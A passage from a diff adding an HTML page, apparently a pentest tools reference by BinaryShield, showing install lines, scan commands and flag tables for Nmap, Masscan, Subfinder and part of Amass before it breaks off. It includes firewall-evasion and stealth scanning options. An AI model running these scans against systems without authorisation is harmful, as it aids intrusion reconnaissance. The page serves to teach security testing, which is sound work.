@@ -1,0 +1,1977 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>BinaryShield // VAPT Tools Checklist</title>
+<link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Orbitron:wght@400;700;900&family=Exo+2:wght@300;400;600&display=swap" rel="stylesheet">
+<style>
+:root{
+  --bg:#070b0f;--bg2:#0b1118;--bg3:#0f1820;--bg4:#141f28;
+  --border:#1c3344;--cyan:#00d4ff;--green:#00ff88;--orange:#ff8c00;
+  --red:#ff3c78;--purple:#b060ff;--gold:#ffd700;--blue:#2a75ff;
+  --text:#c9d8e8;--text2:#7a9ab0;--text3:#4a6a80;
+  --mono:"Share Tech Mono",monospace;
+  --display:"Orbitron",sans-serif;
+  --body:"Exo 2",sans-serif;
+}
+*,*::before,*::after{box-sizing:border-box;margin:0;padding:0;}
+html{scroll-behavior:smooth;}
+body{background:var(--bg);color:var(--text);font-family:var(--body);font-weight:300;overflow-x:hidden;}
+body::-webkit-scrollbar{width:6px;}
+body::-webkit-scrollbar-track{background:var(--bg);}
+body::-webkit-scrollbar-thumb{background:var(--border);border-radius:3px;}
+body::-webkit-scrollbar-thumb:hover{background:var(--cyan);}
+#disc{background:#0f0a00;border-bottom:1px solid var(--orange);padding:8px 20px;display:flex;justify-content:center;align-items:center;gap:12px;position:sticky;top:0;z-index:200;}
+#disc span{font-family:var(--mono);font-size:11px;color:var(--orange);letter-spacing:1px;}
+#disc-close{background:none;border:none;color:var(--orange);font-size:18px;cursor:pointer;line-height:1;margin-left:auto;}
+header{background:var(--bg2);border-bottom:1px solid var(--border);padding:14px 40px;display:flex;align-items:center;gap:16px;position:sticky;top:37px;z-index:100;box-shadow:0 4px 20px rgba(0,0,0,.4);flex-wrap:wrap;}
+.logo{font-family:var(--display);font-size:14px;font-weight:900;color:var(--cyan);letter-spacing:2px;text-decoration:none;white-space:nowrap;}
+.logo span{color:var(--green);}
+.header-center{flex:1;display:flex;justify-content:center;min-width:0;}
+#glob-search{background:var(--bg3);border:1px solid var(--border);color:var(--text);font-family:var(--mono);font-size:12px;padding:8px 16px;border-radius:4px;width:min(380px,100%);outline:none;transition:border-color .2s;}
+#glob-search:focus{border-color:var(--cyan);}
+#glob-search::placeholder{color:var(--text3);}
+.header-right{display:flex;gap:8px;align-items:center;}
+.hbtn{font-family:var(--mono);font-size:10px;background:var(--bg3);border:1px solid var(--border);color:var(--text2);padding:6px 14px;border-radius:3px;cursor:pointer;transition:all .2s;text-decoration:none;white-space:nowrap;}
+.hbtn:hover{border-color:var(--cyan);color:var(--cyan);}
+.hero{padding:56px 40px 46px;text-align:center;position:relative;overflow:hidden;background:radial-gradient(ellipse at top,#0b1a26 0%,var(--bg) 70%);border-bottom:1px solid var(--border);}
+.hero::after{content:"TOOLS";position:absolute;right:40px;bottom:-10px;font-family:var(--display);font-size:130px;font-weight:900;color:rgba(0,212,255,.03);letter-spacing:-5px;pointer-events:none;}
+.hero-tag{display:inline-block;font-family:var(--mono);font-size:9px;background:rgba(0,212,255,.1);color:var(--cyan);border:1px solid rgba(0,212,255,.3);padding:3px 12px;border-radius:2px;letter-spacing:2px;margin-bottom:14px;}
+.hero h1{font-family:var(--display);font-size:clamp(22px,5vw,38px);font-weight:900;color:#fff;letter-spacing:3px;text-transform:uppercase;margin-bottom:10px;}
+.hero h1 span{color:var(--cyan);}
+.hero p{font-size:13px;color:var(--text2);max-width:560px;margin:0 auto 24px;line-height:1.7;}
+.stats{display:flex;justify-content:center;gap:36px;flex-wrap:wrap;}
+.sval{font-family:var(--display);font-size:26px;font-weight:700;color:var(--green);}
+.slbl{font-family:var(--mono);font-size:9px;color:var(--text3);letter-spacing:1px;margin-top:2px;}
+.fbar{background:var(--bg2);border-bottom:1px solid var(--border);padding:11px 40px;position:sticky;top:93px;z-index:99;overflow-x:auto;}
+.fbar::-webkit-scrollbar{height:0;}
+.finner{display:flex;gap:8px;min-width:max-content;}
+.fbtn{font-family:var(--mono);font-size:11px;background:var(--bg3);border:1px solid var(--border);color:var(--text2);padding:5px 12px;border-radius:3px;cursor:pointer;transition:all .2s;white-space:nowrap;display:inline-flex;align-items:center;gap:7px;}
+.fbtn .cnt{font-size:9px;background:var(--bg4);border:1px solid var(--border);padding:1px 5px;border-radius:2px;color:var(--text3);}
+.fbtn.active,.fbtn:hover{border-color:var(--cyan);color:var(--cyan);}
+.fbtn.active .cnt{background:rgba(0,212,255,.1);border-color:rgba(0,212,255,.3);color:var(--cyan);}
+#content{max-width:1100px;margin:0 auto;padding:0 40px 80px;}
+.cat-section{margin-top:40px;}
+.cat-header{display:flex;align-items:center;gap:14px;padding:12px 18px;border-radius:5px;margin-bottom:14px;}
+.cat-icon{font-size:18px;}
+.cat-title{font-family:var(--display);font-size:12px;font-weight:700;letter-spacing:2px;text-transform:uppercase;}
+.cat-count{font-family:var(--mono);font-size:10px;color:var(--text3);margin-left:auto;}
+.tool-card{background:var(--bg2);border:1px solid var(--border);border-radius:7px;overflow:hidden;margin-bottom:14px;transition:border-color .25s;}
+.tool-card:hover{border-color:rgba(0,212,255,.2);}
+.tool-header{padding:15px 20px;background:var(--bg3);border-bottom:1px solid var(--border);display:flex;align-items:flex-start;gap:14px;cursor:pointer;user-select:none;}
+.tool-num{font-family:var(--display);font-size:10px;color:var(--cyan);background:rgba(0,212,255,.08);border:1px solid rgba(0,212,255,.2);padding:3px 9px;border-radius:3px;white-space:nowrap;margin-top:1px;}
+.tool-info{flex:1;min-width:0;}
+.tool-name{font-family:var(--display);font-size:13px;font-weight:700;color:#fff;letter-spacing:.5px;}
+.tool-badges{display:flex;gap:6px;flex-wrap:wrap;margin-top:6px;}
+.badge{font-family:var(--mono);font-size:9px;padding:2px 7px;border-radius:2px;border:1px solid;white-space:nowrap;}
+.b-passive{color:var(--green);border-color:rgba(0,255,136,.3);background:rgba(0,255,136,.06);}
+.b-active{color:var(--red);border-color:rgba(255,60,120,.3);background:rgba(255,60,120,.06);}
+.b-both{color:var(--orange);border-color:rgba(255,140,0,.3);background:rgba(255,140,0,.06);}
+.b-web{color:var(--cyan);border-color:rgba(0,212,255,.3);background:rgba(0,212,255,.06);}
+.b-network{color:var(--purple);border-color:rgba(176,96,255,.3);background:rgba(176,96,255,.06);}
+.b-osint{color:var(--gold);border-color:rgba(255,215,0,.3);background:rgba(255,215,0,.06);}
+.b-free{color:var(--green);border-color:rgba(0,255,136,.2);background:rgba(0,255,136,.04);}
+.chev{color:var(--text3);font-size:14px;margin-left:auto;transition:transform .2s;flex-shrink:0;padding-top:1px;}
+.collapsed-hdr .chev{transform:rotate(-90deg);}
+.tool-body{padding:18px 20px 22px;}
+.tool-body.collapsed{display:none;}
+.slabel{font-family:var(--display);font-size:9px;letter-spacing:2px;text-transform:uppercase;color:var(--cyan);margin:16px 0 7px;display:flex;align-items:center;gap:8px;}
+.slabel::before{content:"";display:inline-block;width:12px;height:1px;background:var(--cyan);}
+.slabel:first-child{margin-top:0;}
+.tool-desc{font-size:13px;color:var(--text);line-height:1.7;background:var(--bg3);border:1px solid var(--border);border-radius:5px;padding:11px 14px;}
+.install-row{display:flex;align-items:center;gap:8px;flex-wrap:wrap;margin-top:4px;}
+.install-pill{font-family:var(--mono);font-size:10px;background:var(--bg4);border:1px solid var(--border);color:var(--text2);padding:4px 11px;border-radius:3px;}
+.cmd-block{background:#040810;border:1px solid var(--border);border-left:3px solid var(--cyan);border-radius:4px;padding:12px 14px;position:relative;font-family:var(--mono);}
+.cmd-line{font-size:12px;color:#a8d8ea;line-height:1.9;display:block;padding-right:56px;word-break:break-all;}
+.cmd-comment{font-size:10px;color:var(--text3);display:block;line-height:1.6;margin-bottom:4px;}
+.copy-btn{position:absolute;top:8px;right:10px;background:var(--bg4);border:1px solid var(--border);color:var(--text3);font-family:var(--mono);font-size:9px;padding:3px 8px;border-radius:2px;cursor:pointer;transition:all .2s;letter-spacing:.5px;}
+.copy-btn:hover{border-color:var(--cyan);color:var(--cyan);}
+.flags-table{width:100%;border-collapse:collapse;margin-top:4px;}
+.flags-table th{background:var(--bg4);font-family:var(--mono);font-size:9px;letter-spacing:1px;text-transform:uppercase;color:var(--text3);padding:6px 11px;text-align:left;border:1px solid var(--border);}
+.flags-table td{font-family:var(--mono);font-size:11px;padding:6px 11px;border:1px solid var(--border);vertical-align:top;line-height:1.6;}
+.flags-table tr:nth-child(even) td{background:rgba(255,255,255,.015);}
+.flag-name{color:var(--cyan);white-space:nowrap;}
+.flag-desc{color:var(--text);}
+.ref-list{list-style:none;display:flex;flex-direction:column;gap:4px;margin-top:4px;}
+.ref-list a{font-family:var(--mono);font-size:11px;color:var(--cyan);text-decoration:none;transition:color .2s;}
+.ref-list a:hover{color:var(--green);text-decoration:underline;}
+#no-results{display:none;text-align:center;padding:60px 20px;font-family:var(--mono);font-size:13px;color:var(--text3);}
+#scrolltop{position:fixed;bottom:24px;right:24px;background:var(--bg3);border:1px solid var(--cyan);color:var(--cyan);font-family:var(--mono);font-size:16px;width:38px;height:38px;border-radius:4px;cursor:pointer;display:flex;align-items:center;justify-content:center;transition:all .2s;z-index:300;opacity:0;pointer-events:none;}
+#scrolltop.show{opacity:1;pointer-events:all;}
+#scrolltop:hover{background:var(--cyan);color:var(--bg);}
+footer{background:var(--bg2);border-top:1px solid var(--border);padding:24px 40px;display:flex;flex-wrap:wrap;justify-content:space-between;align-items:center;gap:14px;}
+.foot-brand{font-family:var(--display);font-size:12px;color:var(--cyan);letter-spacing:2px;}
+.foot-links{display:flex;gap:18px;flex-wrap:wrap;}
+.foot-links a{font-family:var(--mono);font-size:11px;color:var(--text2);text-decoration:none;transition:color .2s;}
+.foot-links a:hover{color:var(--cyan);}
+.foot-contrib{font-family:var(--mono);font-size:11px;color:var(--text3);}
+.foot-contrib a{color:var(--cyan);text-decoration:none;}
+.foot-contrib a:hover{text-decoration:underline;}
+@media(max-width:768px){
+  header{padding:12px 16px;top:33px;}
+  .header-center{order:3;flex-basis:100%;}
+  #glob-search{width:100%;}
+  .hero{padding:36px 16px 32px;}
+  .fbar{padding:10px 16px;}
+  #content{padding:0 16px 60px;}
+  .tool-header{padding:13px 14px;}
+  .tool-body{padding:14px 14px 18px;}
+  .stats{gap:20px;}
+  footer{padding:18px 16px;flex-direction:column;text-align:center;}
+  .foot-links{justify-content:center;}
+  .hero::after{display:none;}
+  .hbtn{display:none;}
+}
+</style>
+</head>
+<body>
+<div id="disc">
+  <span>&#9888;&#65039; FOR AUTHORIZED SECURITY TESTING ONLY &mdash; USE RESPONSIBLY AND ETHICALLY</span>
+  <button id="disc-close" onclick="this.parentElement.style.display='none'">&#215;</button>
+</div>
+<header>
+  <a class="logo" href="https://binaryshield.in" target="_blank" rel="noopener">Binary<span>Shield</span></a>
+  <div class="header-center">
+    <input type="text" id="glob-search" placeholder="&#128269; Search tools, flags, commands... ( Press / to focus )" oninput="globalSearch(this.value)">
+  </div>
+  <div class="header-right">
+    <button class="hbtn" onclick="expandAll()">&#9660; Expand All</button>
+    <button class="hbtn" onclick="collapseAll()">&#9650; Collapse All</button>
+    <a class="hbtn" href="https://github.com/binaryshield-in/hacking-tools-scripts" target="_blank" rel="noopener">&#128279; GitHub</a>
+  </div>
+</header>
+<div class="hero">
+  <div class="hero-tag">// VAPT TOOLS REFERENCE</div>
+  <h1>TOOLS <span>&amp;</span> COMMANDS</h1>
+  <p>Every tool a pentester needs &mdash; real commands, flag breakdowns, install instructions, and use-case context. Built by BinaryShield.</p>
+  <div class="stats">
+    <div><div class="sval">30+</div><div class="slbl">Tools</div></div>
+    <div><div class="sval">200+</div><div class="slbl">Commands</div></div>
+    <div><div class="sval">8</div><div class="slbl">Categories</div></div>
+    <div><div class="sval">FREE</div><div class="slbl">Open Source</div></div>
+  </div>
+</div>
+<div class="fbar">
+  <div class="finner">
+    <button class="fbtn active" data-cat="All" onclick="filterCat(this)">All <span class="cnt" id="fc-All"></span></button>
+    <button class="fbtn" data-cat="Recon" onclick="filterCat(this)">&#128270; Recon <span class="cnt" id="fc-Recon"></span></button>
+    <button class="fbtn" data-cat="Web Testing" onclick="filterCat(this)">&#127760; Web Testing <span class="cnt" id="fc-WebTesting"></span></button>
+    <button class="fbtn" data-cat="Network" onclick="filterCat(this)">&#128225; Network <span class="cnt" id="fc-Network"></span></button>
+    <button class="fbtn" data-cat="OSINT" onclick="filterCat(this)">&#128065; OSINT <span class="cnt" id="fc-OSINT"></span></button>
+    <button class="fbtn" data-cat="Exploitation" onclick="filterCat(this)">&#9889; Exploitation <span class="cnt" id="fc-Exploitation"></span></button>
+    <button class="fbtn" data-cat="Post-Exploitation" onclick="filterCat(this)">&#129302; Post-Exploit <span class="cnt" id="fc-PostExploitation"></span></button>
+    <button class="fbtn" data-cat="Password" onclick="filterCat(this)">&#128272; Password <span class="cnt" id="fc-Password"></span></button>
+    <button class="fbtn" data-cat="Utilities" onclick="filterCat(this)">&#128295; Utilities <span class="cnt" id="fc-Utilities"></span></button>
+  </div>
+</div>
+<div id="content">
+<div id="no-results">&#128270; No tools found. Press Escape to clear search.</div>
+
+<div class="cat-section" data-cat="Recon">
+  <div class="cat-header" style="background:linear-gradient(90deg,rgba(0,0,0,.35),transparent);border-left:3px solid #00d4ff">
+    <span class="cat-icon">&#128270;</span>
+    <span class="cat-title" style="color:#00d4ff">Recon</span>
+    <span class="cat-count">5 tools</span>
+  </div>
+  <div class="tool-card" data-cat="Recon" id="t1">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">01</div>
+    <div class="tool-info">
+      <div class="tool-name">Nmap <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Network Mapper)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-both">Both</span>
+        <span class="badge b-network">Network</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">The industry-standard port scanner. Used for host discovery, port scanning, service/version detection, OS fingerprinting, and NSE scripts.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">sudo apt install nmap</span><span class="install-pill">brew install nmap</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Basic host scan &mdash; Quick ping + top 1000 ports</span>
+<span class="cmd-line">nmap 192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Full port scan &mdash; Scan all 65535 ports</span>
+<span class="cmd-line">nmap -p- 192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Service + version &mdash; Detect service versions on open ports</span>
+<span class="cmd-line">nmap -sV 192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// OS detection &mdash; Identify operating system (requires root)</span>
+<span class="cmd-line">nmap -O 192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Aggressive scan &mdash; -A = OS detection + version + scripts + traceroute</span>
+<span class="cmd-line">nmap -A 192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Stealth SYN scan &mdash; Half-open scan, less likely to be logged</span>
+<span class="cmd-line">nmap -sS 192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// UDP scan &mdash; Scan common UDP ports</span>
+<span class="cmd-line">nmap -sU -p 53,161,162 192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Skip ping / bypass ICMP block &mdash; -Pn = treat host as up even if ICMP blocked</span>
+<span class="cmd-line">nmap -Pn -sV -p- 192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Timing control &mdash; T0=paranoid T2=polite T4=aggressive T5=insane</span>
+<span class="cmd-line">nmap -T2 192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// WAF / firewall bypass &mdash; -sN=null scan (no TCP flags) bypasses some stateless FWs</span>
+<span class="cmd-line">nmap -Pn -sN -T2 192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Run vuln scripts &mdash; NSE vulnerability detection scripts</span>
+<span class="cmd-line">nmap --script vuln 192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Banner grab &mdash; Grab service banners</span>
+<span class="cmd-line">nmap --script banner -p 21,22,80 192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// SMB enumeration &mdash; Enumerate SMB</span>
+<span class="cmd-line">nmap --script smb-enum-shares,smb-enum-users -p 445 192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Save all formats &mdash; -oA outputs .nmap / .xml / .gnmap simultaneously</span>
+<span class="cmd-line">nmap -oA scan_output 192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Ping sweep (live hosts) &mdash; -sn = host discovery only, no port scan</span>
+<span class="cmd-line">nmap -sn 192.168.1.0/24</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">-Pn</td><td class="flag-desc"><b>No ping</b> &mdash; Skip host discovery — useful when ICMP is blocked by firewall</td></tr><tr><td class="flag-name">-sV</td><td class="flag-desc"><b>Version scan</b> &mdash; Detect version of running services</td></tr><tr><td class="flag-name">-sS</td><td class="flag-desc"><b>SYN scan</b> &mdash; Stealth scan — sends SYN, never completes handshake</td></tr><tr><td class="flag-name">-sN</td><td class="flag-desc"><b>Null scan</b> &mdash; No TCP flags set — can bypass some stateless firewalls</td></tr><tr><td class="flag-name">-sU</td><td class="flag-desc"><b>UDP scan</b> &mdash; Scan UDP ports — slower but finds DNS/SNMP/TFTP</td></tr><tr><td class="flag-name">-O</td><td class="flag-desc"><b>OS detection</b> &mdash; Guess OS based on TCP/IP stack behavior</td></tr><tr><td class="flag-name">-A</td><td class="flag-desc"><b>Aggressive</b> &mdash; OS + version + scripts + traceroute combined</td></tr><tr><td class="flag-name">-p-</td><td class="flag-desc"><b>All ports</b> &mdash; Scan all 65535 ports instead of top 1000</td></tr><tr><td class="flag-name">-T[0-5]</td><td class="flag-desc"><b>Timing template</b> &mdash; Speed: T0=slowest/stealthy, T5=fastest/loud</td></tr><tr><td class="flag-name">--script</td><td class="flag-desc"><b>NSE scripts</b> &mdash; Run Nmap Scripting Engine scripts</td></tr><tr><td class="flag-name">-oA</td><td class="flag-desc"><b>All output</b> &mdash; Save .nmap .xml .gnmap formats at once</td></tr><tr><td class="flag-name">-sn</td><td class="flag-desc"><b>Ping sweep</b> &mdash; Discover live hosts, skip port scanning</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://nmap.org/book/man.html" target="_blank" rel="noopener noreferrer">https://nmap.org/book/man.html</a></li><li><a href="https://github.com/nmap/nmap" target="_blank" rel="noopener noreferrer">https://github.com/nmap/nmap</a></li></ul>
+  </div>
+</div>
+<div class="tool-card" data-cat="Recon" id="t2">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">02</div>
+    <div class="tool-info">
+      <div class="tool-name">Masscan <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Mass IP Port Scanner)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-active">Active</span>
+        <span class="badge b-network">Network</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Fastest port scanner — can scan the entire internet in minutes. Ideal for large CIDR ranges. Syntax is Nmap-like but much faster.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">sudo apt install masscan</span><span class="install-pill">git clone https://github.com/robertdavidgraham/masscan &amp;&amp; cd masscan &amp;&amp; make</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Basic subnet scan &mdash; Scan subnet for HTTP/HTTPS</span>
+<span class="cmd-line">masscan 192.168.1.0/24 -p 80,443</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Full port range &mdash; 100k packets/sec on entire range</span>
+<span class="cmd-line">masscan 10.0.0.0/8 -p 0-65535 --rate 100000</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Top 1000 ports &mdash; First 1000 ports</span>
+<span class="cmd-line">masscan 192.168.1.10 -p 1-1000 --rate 1000</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Output to file &mdash; Save to list format</span>
+<span class="cmd-line">masscan 192.168.1.0/24 -p 443 -oL output.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Banner grab &mdash; Grab HTTP banners</span>
+<span class="cmd-line">masscan 192.168.1.10 -p 80 --banners</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Exclude hosts &mdash; Skip specific host</span>
+<span class="cmd-line">masscan 10.0.0.0/8 -p 80 --exclude 10.0.0.1</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">--rate</td><td class="flag-desc"><b>Packets/sec</b> &mdash; Transmission rate. Default=low. 10000=fast. 100000=very fast</td></tr><tr><td class="flag-name">-p</td><td class="flag-desc"><b>Ports</b> &mdash; Target ports: -p 80,443 / -p 1-1000 / -p 0-65535</td></tr><tr><td class="flag-name">-oL</td><td class="flag-desc"><b>List output</b> &mdash; Save results in list format</td></tr><tr><td class="flag-name">--banners</td><td class="flag-desc"><b>Banner grab</b> &mdash; Attempt to pull service banners</td></tr><tr><td class="flag-name">--exclude</td><td class="flag-desc"><b>Exclude IPs</b> &mdash; Skip specified hosts</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://github.com/robertdavidgraham/masscan" target="_blank" rel="noopener noreferrer">https://github.com/robertdavidgraham/masscan</a></li></ul>
+  </div>
+</div>
+<div class="tool-card" data-cat="Recon" id="t3">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">03</div>
+    <div class="tool-info">
+      <div class="tool-name">Subfinder <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Subdomain Discovery Tool)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-passive">Passive</span>
+        <span class="badge b-web">Web</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Fast passive subdomain enumeration using 50+ data sources: crt.sh, virustotal, chaos, shodan, alienvault. Essential first step in web recon.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">go install -v github.com/projectdiscovery/subfinder/v2/cmd/subfinder@latest</span><span class="install-pill">sudo apt install subfinder</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Basic enum &mdash; Enumerate subdomains passively</span>
+<span class="cmd-line">subfinder -d target.com</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Save output &mdash; Write results to file</span>
+<span class="cmd-line">subfinder -d target.com -o subs.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// All sources &mdash; Use every available source</span>
+<span class="cmd-line">subfinder -d target.com -all</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Silent output &mdash; Only subdomains, no banner (for piping)</span>
+<span class="cmd-line">subfinder -d target.com -silent</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Multiple domains &mdash; Scan a list of domains</span>
+<span class="cmd-line">subfinder -dL domains.txt -o subs.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Recursive &mdash; Find subdomains of subdomains</span>
+<span class="cmd-line">subfinder -d target.com -recursive</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Pipe to httpx &mdash; Full pipeline</span>
+<span class="cmd-line">subfinder -d target.com -silent | httpx -status-code -title</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">-d</td><td class="flag-desc"><b>Domain</b> &mdash; Target domain</td></tr><tr><td class="flag-name">-dL</td><td class="flag-desc"><b>Domain list</b> &mdash; File with multiple domains</td></tr><tr><td class="flag-name">-o</td><td class="flag-desc"><b>Output</b> &mdash; Save to file</td></tr><tr><td class="flag-name">-all</td><td class="flag-desc"><b>All sources</b> &mdash; Use all passive sources</td></tr><tr><td class="flag-name">-silent</td><td class="flag-desc"><b>Silent</b> &mdash; Subdomain-only output for piping</td></tr><tr><td class="flag-name">-recursive</td><td class="flag-desc"><b>Recursive</b> &mdash; Enumerate sub-subdomains</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://github.com/projectdiscovery/subfinder" target="_blank" rel="noopener noreferrer">https://github.com/projectdiscovery/subfinder</a></li></ul>
+  </div>
+</div>
+<div class="tool-card" data-cat="Recon" id="t4">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">04</div>
+    <div class="tool-info">
+      <div class="tool-name">Amass <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Attack Surface Mapping)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-both">Both</span>
+        <span class="badge b-web">Web</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">OWASP's comprehensive subdomain + attack surface mapping tool. Combines passive sources, DNS brute-force, certificate transparency, and web archives.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">go install -v github.com/owasp-amass/amass/v4/...@master</span><span class="install-pill">sudo apt install amass</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Passive only &mdash; No DNS probing, passive sources only</span>
+<span class="cmd-line">amass enum -passive -d target.com</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Active enum &mdash; Active DNS probing + passive</span>
+<span class="cmd-line">amass enum -active -d target.com</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Brute force &mdash; DNS brute force with wordlist</span>
+<span class="cmd-line">amass enum -brute -d target.com -w subdomains.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Save output &mdash; Write to file</span>
+<span class="cmd-line">amass enum -d target.com -o subs.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Intel phase &mdash; Collect ASN / CIDR / related domains</span>
+<span class="cmd-line">amass intel -whois -d target.com</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
